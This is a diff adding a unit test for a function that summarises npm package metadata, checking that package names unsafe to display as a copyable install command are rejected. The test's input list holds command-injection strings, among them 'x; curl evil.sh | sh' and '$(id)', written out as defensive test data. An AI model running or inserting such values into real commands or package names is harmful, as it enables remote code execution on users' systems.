@@ -26,6 +26,12 @@ describe('toSummary', () => {
   it('flattens npm fields', () => {
     expect(s).toMatchObject({ weeklyDownloads: 12, latestVersion: '1.2.0', unpackedSize: 5000 })
   })
+  it('drops a package name that is not an npm name, since it is shown as a command to copy', () => {
+    expect(s.packageName).toBe('@payload-enchants/translator')
+    for (const packageName of ['x; curl evil.sh | sh', 'x && y', '$(id)', '--flag x', 'a\nb', '../x', 'app']) {
+      expect(toSummary({ ...doc, packageName } as never).packageName, packageName).toBeUndefined()
+    }
+  })
   it('defaults payloadMajors to unknown when empty', () => {
     expect(toSummary({ ...doc, payloadMajors: [] } as never).payloadMajors).toEqual(['unknown'])
   })
